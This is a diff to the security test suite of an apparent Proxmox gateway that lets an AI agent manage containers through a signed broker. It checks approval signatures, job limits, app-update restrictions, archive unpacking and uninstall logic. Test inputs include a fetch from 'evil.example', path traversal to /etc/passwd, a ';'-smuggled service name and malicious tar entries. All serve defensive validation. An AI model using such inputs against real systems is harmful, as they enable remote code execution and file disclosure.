@@ -93,6 +93,17 @@ def run_offline_tests():
     tmpdir = Path(tempfile.mkdtemp(prefix="ct-broker-test-"))
     br.AUDIT_LOG = tmpdir / "audit.jsonl"
     br.LOCK_FILE = tmpdir / "broker.lock"
+    for unsigned in ({"verb": "restart", "service": "x"}, {"verb": "update"}, {"verb": "cleanup", "target": "apt", "dry_run": False},
+                     {"verb": "compose", "project": "app", "action": "up"}, {"verb": "compose", "project": "app", "action": "restart"}):
+        for rid in ({}, {"request_id": "ab" * 8}, {"request_id": "ab" * 8, "approval": {"expires": 1, "mac": "x"}}):
+            try:
+                br.handle_request({**unsigned, **rid}, {"ops_enabled": True})
+                raise AssertionError(f"change without signature: {unsigned}")
+            except PermissionError:
+                pass
+    br._approved_job = True  # the tests below look at what comes after the signature
+    br.APPROVAL_KEY = tmpdir / "approval_key"
+    br.APPROVAL_KEY.write_text("5e" * 32)
 
     ops_cfg = {
         "ops_enabled": True,
@@ -321,7 +332,7 @@ def run_offline_tests():
     print("[PASS] 12. compose ps (NDJSON + JSON array) & pre/post service_diff")
 
     run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg)
-    print("\nALL 16 HOST-FREE BROKER SECURITY TESTS PASSED!")
+    print("\nALL 18 HOST-FREE BROKER SECURITY TESTS PASSED!")
 
 
 def run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg):
@@ -345,6 +356,66 @@ def run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg):
     for bad in ({"since": "--follow"}, {"since": "1d"}, {"since": 5}, {"lines": 0}, {"lines": 501}, {"lines": "80"}, {"lines": True}):
         assert rejected({"verb": "compose", "project": "app", "action": "logs", **bad}, ops_cfg, ValueError), bad
     print("[PASS] 12a. Log tail keeps the newest lines, redacts before cutting, validates since/lines")
+
+    # 12e. Jobs: strict verbs, one at a time, result or interrupted. Updates keep the newest output and are not killed
+    br.JOB_DIR = Path(tempfile.mkdtemp(prefix="ct-broker-jobs-")) / "jobs"
+    rid = "0123456789abcdef"
+    start = {"verb": "start", "request_id": rid, "job": {"verb": "update"}}
+    for job in ({"verb": "restart", "service": "x"}, {"verb": "start"}, {"verb": "compose", "action": "logs"}, "update", None):
+        assert rejected({**start, "job": job}, ops_cfg, ValueError), job
+    assert rejected({"verb": "start", "job": {"verb": "update"}}, ops_cfg, ValueError), "job without id"
+    off = {**ops_cfg, "ops_enabled": False}
+    assert rejected(start, off, PermissionError) and rejected({"verb": "job"}, off, PermissionError)
+    assert rejected(start, ops_cfg, PermissionError), "job without signature"
+    with mock.patch.object(br, "run_cmd", return_value=(0, "active\n", "")) as run, mock.patch.object(br, "check_approval"):
+        with br.ops_lock():
+            assert rejected(start, ops_cfg, RuntimeError) and not run.called
+        assert br.handle_request(start, ops_cfg)["job_id"] == rid
+        assert run.call_args.args[0][-2:] == ["--job", rid] and "--property=RefuseManualStop=yes" in run.call_args.args[0]
+        assert br.handle_request({"verb": "job"}, ops_cfg)["state"] == "running"
+        assert rejected(start, ops_cfg, ValueError), "same job twice"
+    with mock.patch.object(br, "run_cmd", return_value=(3, "inactive\n", "")):
+        assert br.handle_request({"verb": "job", "job_id": rid, "wait": 5}, ops_cfg)["state"] == "interrupted"
+        with mock.patch.object(br, "load_config", return_value=ops_cfg), \
+             mock.patch.object(br, "handle_packages", return_value={"exit_code": 0}):
+            assert br.run_job(rid) == 0
+        done = br.handle_request({"verb": "job"}, ops_cfg)
+        assert done["state"] == "finished" and done["result"]["exit_code"] == 0, done
+        for bad in ({"job_id": "../x"}, {"job_id": "ffffffff"}, {"wait": 46}, {"wait": True}):
+            assert rejected({"verb": "job", **bad}, ops_cfg, ValueError), bad
+    rc, out, _ = br.run_cmd([sys.executable, "-c", "print('A' * 200000 + 'END')"], max_bytes=4096, keep_tail=True)
+    assert rc == 0 and len(out) == 4096 and out.endswith("END\n"), (rc, len(out))
+    print("[PASS] 12e. Jobs run only fixed verbs, one at a time, and keep their result")
+
+    # 12f. App updates: only with permission, only the updater of the community scripts, versions before and after
+    updater = Path(tempfile.mkdtemp(prefix="ct-broker-app-")) / "update"
+    app_cfg = {**ops_cfg, "app_update": True}
+    with mock.patch.object(br, "_approved_job", False):
+        assert rejected({"verb": "app-update"}, app_cfg, PermissionError), "runs only as an approved job"
+    with mock.patch.object(br, "APP_UPDATER", updater), mock.patch.object(br, "_approved_job", True):
+        assert rejected({"verb": "app-update"}, app_cfg, ValueError), "no updater"
+        uid = mock.patch.object(br.os, "lstat", return_value=mock.Mock(st_mode=0o100755, st_uid=0))
+        for text, slug in (('export SCRIPT_SLUG="zigbee2mqtt"\nexport X="https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main"', "zigbee2mqtt"),
+                           ('bash -c "$(curl -fsSL https://github.com/tteck/Proxmox/raw/main/ct/adguard.sh)"', "adguard")):
+            updater.write_text(text)
+            with uid:
+                assert br.app_slug() == slug
+        for text in ("curl https://evil.example/ct/x.sh", "echo community-scripts", ""):
+            updater.write_text(text)
+            with uid:
+                assert rejected({"verb": "app-update"}, app_cfg, PermissionError), text
+        updater.write_text('# https://github.com/community-scripts/ProxmoxVE/raw/main/ct/demo.sh')
+        for st in (mock.Mock(st_mode=0o100777, st_uid=0), mock.Mock(st_mode=0o100755, st_uid=1000), mock.Mock(st_mode=0o120777, st_uid=0)):
+            with mock.patch.object(br.os, "lstat", return_value=st):
+                assert rejected({"verb": "app-update"}, app_cfg, PermissionError), st
+        assert rejected({"verb": "app-update"}, ops_cfg, PermissionError), "needs permission"
+        with uid, mock.patch.object(br, "app_versions", side_effect=[{"demo": "1.0"}, {"demo": "1.1"}, {}, {}]), \
+             mock.patch.object(br, "run_change", side_effect=[{"exit_code": 0}, {"exit_code": 114}]) as run:
+            res = br.handle_request({"verb": "app-update"}, app_cfg)
+            assert res["changed"] == {"demo": ["1.0", "1.1"]} and "reason" not in res, res
+            assert "PHS_SILENT=1" in run.call_args.args[2] and run.call_args.args[2][-2:] == ["bash", str(updater)]
+            assert "disk" in br.handle_request({"verb": "app-update"}, app_cfg)["reason"]
+    print("[PASS] 12f. App updates run only the community script updater, with permission")
 
     # 12b. A crash loop is unhealthy although systemctl restart succeeded. deny_logs also covers these log lines
     def fake_systemctl(state):
@@ -431,11 +502,53 @@ def run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg):
 
 
 def run_pve_mcp_selftest():
-    import subprocess
-    proc = subprocess.run([sys.executable, "-I", str(ROOT / "pve-mcp"), "--selftest"],
-                          capture_output=True, text=True, encoding="utf-8", errors="replace", timeout=60)
-    assert proc.returncode == 0, proc.stdout + proc.stderr
-    print("[PASS] 13. pve-mcp --selftest (14 CLI tests)")
+    for lang in ("en", "de"):
+        proc = subprocess.run([sys.executable, "-I", str(ROOT / "pve-mcp"), "--selftest"], env={**os.environ, "MCP_LANG": lang},
+                              capture_output=True, text=True, encoding="utf-8", errors="replace", timeout=60)
+        assert proc.returncode == 0, proc.stdout + proc.stderr
+    print("[PASS] 13. pve-mcp --selftest in English and German (14 CLI tests)")
+
+
+def run_language_test():
+    """German text may only stand as the first of the two texts in L(german, english)."""
+    german = re.compile(r"[äöüÄÖÜß]|\b(nicht|und|der|die|das|ist|oder|kein|keine|wird|bitte|für|mit)\b", re.I)
+    tree = ast.parse((ROOT / "pve-mcp").read_text(encoding="utf-8"))
+    found = []
+
+    def text(node) -> str:
+        if isinstance(node, ast.Constant):
+            return node.value if isinstance(node.value, str) else ""
+        return "".join(text(v) if isinstance(v, ast.Constant) else "{}" for v in node.values) if isinstance(node, ast.JoinedStr) else ""
+
+    def visit(node):
+        if isinstance(node, ast.Expr) and isinstance(node.value, ast.Constant):  # docstring
+            return
+        if isinstance(node, ast.FunctionDef) and node.name in ("selftest", "cmd_language"):
+            return
+        if isinstance(node, ast.Call) and getattr(node.func, "id", "") == "L":
+            de, en = node.args
+            if german.search(text(en)) or not text(en).strip():
+                found.append((node.lineno, text(en)))
+            # The same values must appear in both
+            if isinstance(de, ast.JoinedStr) and isinstance(en, ast.JoinedStr):
+                n = [sum(isinstance(v, ast.FormattedValue) for v in x.values) for x in (de, en)]
+                assert n[0] == n[1], (node.lineno, text(de), text(en))
+            return
+        if text(node) and german.search(text(node)):
+            found.append((node.lineno, text(node)))
+        for child in ast.iter_child_nodes(node):
+            if not isinstance(node, ast.JoinedStr) or isinstance(child, ast.FormattedValue):
+                visit(child)
+    visit(tree)
+    assert not found, f"text without translation: {found[:5]}"
+    for name in ("install.sh", "enroll-ct.sh"):
+        lines = (ROOT / name).read_text(encoding="utf-8").split("\n")
+        open_text = False
+        for i, line in enumerate(lines, 1):
+            open_text = open_text or "$(L '" in line
+            assert not re.search(r"[äöüÄÖÜß]|\b(nicht|und|kein|keine|wird|bitte)\b", line.split("  # ")[0]) or line.lstrip().startswith("#") or "$(L " in line or open_text, (name, i, line)
+            open_text = open_text and not line.endswith("')\"")
+    print("[PASS] 13c. Every text of the command line exists in English and German")
 
 
 def run_log_consent_test():
@@ -454,15 +567,15 @@ def run_log_consent_test():
 
     def flags(flag, old, picked=None, journal=None):
         """Log flags passed on: run `pve-mcp add` up to the enrollment script. picked: menu answer, None = --yes."""
-        args = argparse.Namespace(vmid=110, ip=None, compose=[], protect=[], ops=False, yes=picked is None,
+        args = argparse.Namespace(vmid=110, ip=None, compose=[], protect=[], ops=False, no_shell=False, app_update=False, yes=picked is None,
                                   deny_logs=flag, host_fingerprint=None)
         enroll, menu = mock.Mock(side_effect=Reached), mock.Mock(return_value=picked)
         with tempfile.TemporaryDirectory() as td, contextlib.ExitStack() as stack:
             (Path(td) / "ai_ops_key.pub").write_text("pub")
-            for name, value in (("CONFIG_DIR", Path(td)), ("mcp_ip", lambda: "192.0.2.1"), ("tcp22", lambda _ip: "ok"),
+            for name, value in (("CONFIG_DIR", Path(td)), ("OPT_DIR", ROOT), ("mcp_ip", lambda: "192.0.2.1"), ("tcp22", lambda _ip: "ok"),
                                 ("load_targets", lambda: {"containers": {"110": {"deny_logs": old, "journal": journal}} if old is not None else {}}),
                                 ("inspect_ct", lambda *_a: ("192.0.2.2", "web", {})), ("root_session", session),
-                                ("choose_access", lambda *_a: (False, {}, [])), ("ask", lambda *_a, **_k: True),
+                                ("choose_access", lambda *_a: (False, True, {}, [], [], False)), ("ask", lambda *_a, **_k: True),
                                 ("menu", menu), ("run_enroll_script", enroll)):
                 stack.enter_context(mock.patch.object(cli, name, value))
             stack.enter_context(mock.patch.object(sys, "stdin", mock.Mock(isatty=lambda: True)))
@@ -485,6 +598,66 @@ def run_log_consent_test():
     print("[PASS] 13a. pve-mcp add asks for log access, --yes never opens the journal or lifts a log lock")
 
 
+def run_upgrade_test():
+    import tarfile
+    loader = importlib.machinery.SourceFileLoader("pve_mcp_up", str(ROOT / "pve-mcp"))
+    cli = importlib.util.module_from_spec(importlib.util.spec_from_loader("pve_mcp_up", loader))
+    loader.exec_module(cli)
+    shipped = re.search(r"^FILES=\(([^)]+)\)$", (ROOT / "install.sh").read_text(encoding="utf-8"), re.M).group(1).split()
+    assert set(shipped) == set(cli.INSTALL), set(shipped) ^ set(cli.INSTALL)
+
+    def archive(files, commit="a" * 40):
+        buf = io.BytesIO()
+        with tarfile.open(fileobj=buf, mode="w:gz", format=tarfile.PAX_FORMAT, pax_headers={"comment": commit}) as tar:
+            for name, kind in files:
+                m = tarfile.TarInfo(name)
+                m.type, m.linkname, m.size = kind, "/etc/passwd" if kind != tarfile.REGTYPE else "", 1 if kind == tarfile.REGTYPE else 0
+                tar.addfile(m, io.BytesIO(b"x") if m.size else None)
+        return buf.getvalue()
+    reg = tarfile.REGTYPE
+    with tempfile.TemporaryDirectory() as td:
+        dest = Path(td) / "a" / "b"
+        dest.mkdir(parents=True)
+        assert cli.unpack(archive([("r/pve-mcp", reg), ("r/web/x", reg), ("r/../../evil", reg), ("/r//evil2", reg), ("r/link", tarfile.SYMTYPE)]), dest) == "a" * 40
+        assert sorted(str(p.relative_to(td)) for p in Path(td).rglob("*") if not p.is_dir()) == ["a/b/pve-mcp", "a/b/web/x"]
+        for bad in (archive([("r/pve-mcp", reg)], "x"), archive([("r/other", reg)])):
+            try:
+                cli.unpack(bad, Path(tempfile.mkdtemp(dir=td)))
+                raise AssertionError("incomplete archive accepted")
+            except cli.CliError:
+                pass
+        # Install and roll back: contents, modes and files that did not exist before
+        root = Path(td) / "root"
+        old = root / "opt/proxmox-mcp/server.py"
+        old.parent.mkdir(parents=True)
+        old.write_text("old")
+        old.chmod(0o600)
+        before = cli.install_files(ROOT, root)
+        assert old.read_bytes() == (ROOT / "server.py").read_bytes() and (root / "usr/local/sbin/pve-mcp").stat().st_mode & 0o777 == 0o755
+        assert (root / "opt/proxmox-mcp/web/index.html").is_file() and len(before) == len(cli.INSTALL)
+        cli.restore_files(before)
+        assert [p for p in root.rglob("*") if p.is_file()] == [old] and old.read_text() == "old" and old.stat().st_mode & 0o777 == 0o600
+        cli.CONFIG_DIR = Path(td)
+        for name in ("ai_ops_key.pub", "broker_key.pub"):
+            (Path(td) / name).write_text(name)
+        with mock.patch.object(cli, "mcp_ip", lambda: "192.0.2.1"):
+            args = cli.enroll_args({"access": "ops", "protect_paths": ["/a b"], "compose": {"x": "/opt/x"}, "shell": False,
+                                    "app_update": True, "journal": True, "deny_logs": True})
+            assert args[6:] == ["--protect", "/a b", "--ops", "--broker-pubkey", "broker_key.pub", "--compose", "x=/opt/x",
+                                "--no-shell", "--app-update", "--deny-logs"], args
+            assert cli.enroll_args({"access": "unprivileged", "journal": True})[6:] == ["--allow-journal"]
+        # Which containers are updated by themselves
+        targets = {"containers": {"1": {"access": "ops", "agent": "old", "host": "h"}, "2": {"access": "ops"}, "3": {"access": "unprivileged", "agent": "old"},
+                                  "4": {"access": "none"}, "5": {"access": "ops", "agent": cli.agent_version(ROOT)}}}
+        done = []
+        with mock.patch.multiple(cli, OPT_DIR=ROOT, load_targets=lambda: targets, upgrade_container=lambda v, e: done.append(v),
+                                 check_one=lambda *_: {"ok": True}, update_status=lambda fn: None), \
+             mock.patch.object(sys, "stdout", io.StringIO()) as out:
+            assert cli.upgrade_containers() is False and done == [1], done
+            assert "pve-mcp add 2" in out.getvalue() and "pve-mcp add 3" in out.getvalue() and "pve-mcp add 5" not in out.getvalue()
+    print("[PASS] 13b. pve-mcp upgrade: archive, file list, rollback, rights of the containers")
+
+
 def run_upid_regex_test():
     tree = ast.parse((ROOT / "server.py").read_text(encoding="utf-8"))
     pattern = None
@@ -504,7 +677,7 @@ def run_upid_regex_test():
     ns = load_server_subset({
         "get_failed_task_log", "UPID_RE", "NODE_RE", "sanitize_text", "MAX_OUTPUT_CHARS",
         "_STRIP_RE", "REDACT_PATTERNS",
-    }, fetch=fetch, pve_request=request)
+    }, fetch=fetch, pve_get=request)
     log = ns["get_failed_task_log"]("proxmox", good, 2)
     assert log["lines"] == ["end", "token=[REDACTED]"] and log["truncated"]
     assert fetch.call_args.args[0].endswith("start=7000&limit=2")
@@ -879,6 +1052,24 @@ def run_gateway_ssh_tests():
     print("[PASS] 26a. ssh '--' before the destination, broker reply sanitizing, malformed compose entries")
 
 
+def run_job_reply_tests():
+    ns = load_server_subset({"job_reply"}, sanitize_text=lambda t, *_: t)
+    reply = ns["job_reply"]
+    assert reply(110, {"state": "finished", "job_id": "a", "result": {"exit_code": 0}}) == \
+        {"state": "finished", "job_id": "a", "exit_code": 0}
+    assert "job_status(vmid=110" in reply(110, {"state": "running", "job_id": "a"})["note"]
+    assert "repair_packages" in reply(110, {"state": "interrupted"})["note"]
+    try:
+        reply(110, {"state": "finished", "result": {"error": "policy_denied"}})
+        raise AssertionError("a failed job must raise")
+    except RuntimeError:
+        pass
+    src = (ROOT / "server.py").read_text(encoding="utf-8")
+    assert not re.search(r"\"(POST|PUT|DELETE)\"", src), "the MCP server only reads from Proxmox"
+    assert src.count("mcp.tool(") == 1, "tools must be registered with @tool, otherwise they block the event loop"
+    print("[PASS] 26b. Job replies, tools run in threads, no write access to Proxmox")
+
+
 def run_host_tests():
     import datetime
     from zoneinfo import ZoneInfo
@@ -914,14 +1105,15 @@ def run_host_tests():
     fetch = mock.Mock(side_effect=fake_fetch)
     request = mock.Mock()
     ns = load_server_subset({
-        "NODE_RE", "HOST_LOG_SOURCE", "GUEST_CONFIG_KEYS", "GUEST_DEVICE_RE", "validate_vmid",
+        "NODE_RE", "HOST_SERVICE_RE", "GUEST_CONFIG_KEYS", "GUEST_DEVICE_RE", "validate_vmid",
         "online_nodes", "_require_online_node", "_host_timing", "get_host_diagnostics", "get_disk_smart",
         "get_host_journal", "get_guest_details", "get_disk_health", "_api_error", "pick", "sanitize_text", "MAX_OUTPUT_CHARS",
         "_STRIP_RE", "REDACT_PATTERNS",
-    }, fetch=fetch, pve_request=request, http=http, datetime=datetime, ZoneInfo=ZoneInfo)
+    }, fetch=fetch, pve_get=request, http=http, datetime=datetime, ZoneInfo=ZoneInfo)
     journal, smart = ns["get_host_journal"], ns["get_disk_smart"]
     for fn, args in [(journal, ("../pve",)), (journal, ("pve", "recent&service=ssh")),
-                     (journal, ("pve", "recent", 101)), (smart, ("pve", "/dev/../etc/passwd"))]:
+                     (journal, ("pve", "recent", 201)), (journal, ("pve", "recent", 50, "bad;svc")),
+                     (smart, ("pve", "/dev/../etc/passwd"))]:
         try:
             fn(*args)
         except ValueError:
@@ -953,16 +1145,19 @@ def run_host_tests():
     assert "lines" not in denied and request.call_count == 1
     prefix = "Nov 14 23:10:00 pve "
     entries = [{"t": prefix + msg} for msg in (
-        "sshd[2]: hidden", "kernel: command line: hidden", "kernel: token=hidden",
+        "pveproxy[2]: worker started", "kernel: command line: hidden", "kernel: token=hidden",
         "kernel: GPU reset", "smartd[22]: disk warning", "kernel: disk\u200b failure",
     )]
     request.side_effect = [([], 725), (entries, 725)]
-    log = journal("pve", "pre_boot", 2)
+    log = journal("pve", "pre_boot", 3)
     assert log["available"] and log["truncated"] and log["untrusted"] and "hidden" not in str(log)
-    assert log["lines"] == [prefix + "smartd[22]: disk warning", prefix + "kernel: disk failure"]
+    assert log["lines"] == [prefix + "kernel: GPU reset", prefix + "smartd[22]: disk warning", prefix + "kernel: disk failure"]
     assert log["until"] == "2023-11-14 23:11:19" and log["since"] == "2023-11-14 22:11:19"
-    method, path = request.call_args.args
-    assert method == "GET" and path.startswith(base + "syslog?") and "start=225&limit=500" in path
+    path, = request.call_args.args
+    assert path.startswith(base + "syslog?") and "start=225&limit=500" in path
+    request.side_effect = [(entries, len(entries))]
+    filtered = journal("pve", "recent", 10, "pveproxy")
+    assert filtered["available"] and filtered["lines"] == [prefix + "pveproxy[2]: worker started"] and filtered["service"] == "pveproxy"
     print("[PASS] 27. Host journal permission denial, time bounds, paging, filtering and redaction")
 
 
@@ -993,7 +1188,7 @@ def run_trend_test():
 def run_installer_test():
     root = Path(__file__).resolve().parents[1]
     src = (root / "install.sh").read_text(encoding="utf-8")
-    files = re.search(r"^FILES=\((.+)\)$", src, re.M).group(1).split()
+    files = re.search(r"^FILES=\(([^)]+)\)$", src, re.M).group(1).split()
     setup = src.split("SETUP_SH='", 1)[1].split("\n'\n", 1)[0]
     assert all((root / f).is_file() and f in setup for f in files), files
     needed = set(re.findall(r"^([A-Z_]+)=", (root / "env.example").read_text(encoding="utf-8"), re.M))
@@ -1015,7 +1210,8 @@ def run_installer_test():
         assert "saddr != { 192.0.2.1, 192.0.2.2 } counter drop" in rules("127.0.0.1,192.0.2.1,192.0.2.2").stdout
         assert "dport 8443 counter drop" in rules("127.0.0.1").stdout
         allowed = rules("*")
-        assert allowed.returncode == 0 and "chain input" in allowed.stdout and "drop" not in allowed.stdout
+        assert allowed.returncode == 0 and "chain input" in allowed.stdout and "dport 8443" not in allowed.stdout
+        assert "dport 8444 ip saddr != { 10.0.0.0/8" in allowed.stdout, "website: private networks only by default"
         assert rules("127.0.0.1,*").returncode != 0 and rules("alle").returncode != 0
     print("[PASS] 29. Client filter: listed, loopback only, all and invalid")
 
@@ -1054,6 +1250,31 @@ drop_key
             assert calls.count("exec 121 -- sed -i /pve-mcp-enroll/d") == 1, calls
             assert "exec 199 -- rm -rf /run/pve-mcp/enroll-121" in calls, calls
             assert (f"pve-mcp add 121 --host-fingerprint {fp}" in calls) is (len(args) < 3), calls
+    # Uninstall: only a gateway of this installer, and users only if no other gateway needs them
+    fakes = """pct() {
+  echo "pct $*" >> "$LOG"
+  case "$1 $2" in "config 200") echo "description: proxmox-agent-gateway%3A MCP-Gateway" ;; "config "*) echo "hostname: other" ;; "status 200") echo "status: running" ;; esac
+  [[ "$*" != *"remove --all"* ]] || return "$RC"
+}
+pveum() { echo "pveum $*" >> "$LOG"; [[ "$*" != *"token list"* ]] || echo "$TOKENS"; }
+uninstall "$ID"
+"""
+    with tempfile.TemporaryDirectory() as tmp:
+        script, log = Path(tmp) / "t.sh", Path(tmp) / "log"
+        script.write_text(src.replace('\nmain "$@"\n', "\n" + fakes), encoding="utf-8")
+
+        def run_uninstall(answers, number="200", tokens="[]", rc=0):
+            log.write_text("")
+            out = subprocess.run(["bash", str(script)], capture_output=True, text=True, input=answers,
+                                 env={"PATH": "/usr/bin:/bin", "LOG": str(log), "ID": number, "TOKENS": tokens, "RC": str(rc)})
+            return out, log.read_text()
+        out, calls = run_uninstall("\ny\n")
+        assert out.returncode == 0 and "pct destroy 200 --purge" in calls and calls.index("remove --all") < calls.index("destroy"), (out, calls)
+        assert "pveum user delete ai-agent@pve" in calls and "pveum role delete AIGuestControl" in calls, calls
+        assert "user delete" not in run_uninstall("\ny\n", tokens='[{"tokenid":"gw201"}]')[1]
+        for answers, number, rc in (("\n", "121", 0), ("\nn\n", "200", 0), ("\ny\nn\n", "200", 1)):
+            out, calls = run_uninstall(answers, number, rc=rc)
+            assert out.returncode != 0 and "destroy" not in calls and "stop" not in calls, (out, calls)
     print("[PASS] 30. Host enrollment rejects malformed keys and always removes the temporary key")
 
 
@@ -1088,7 +1309,7 @@ def run_live_mcp_tests():
         "list_enrolled_containers",
         "run_in_container", "restart_service", "update_container",
         "compose_action", "check_container_policy",
-        "repair_packages", "cleanup", "disk_usage", "docker_status",
+        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status", "update_app", "run_as_root", "guest_power", "set_guest_resources",
     }
     assert set(tools) == expected_tools, f"Tool mismatch: {set(tools) ^ expected_tools}"
     # Verify MCP tool annotations and read-only diagnostics.
@@ -1109,7 +1330,7 @@ def run_live_mcp_tests():
         "get_pbs_task_log",
         "run_in_container", "restart_service", "update_container",
         "compose_action", "check_container_policy",
-        "repair_packages", "cleanup", "disk_usage", "docker_status",
+        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status", "update_app", "run_as_root", "guest_power", "set_guest_resources",
     }
     ro_results = {}
     for name in sorted(ro_no_args):
@@ -1185,12 +1406,15 @@ if __name__ == "__main__":
     except ImportError:
         print("[SKIP] 1-12. Broker tests need Linux (fcntl/select on pipes); run them on Linux/WSL")
     run_pve_mcp_selftest()
+    run_language_test()
     if sys.platform == "linux":
         run_log_consent_test()
+        run_upgrade_test()
     run_upid_regex_test()
     run_pbs_offline_tests()
     run_backup_tests()
     run_gateway_ssh_tests()
+    run_job_reply_tests()
     run_host_tests()
     run_trend_test()
     run_installer_test()
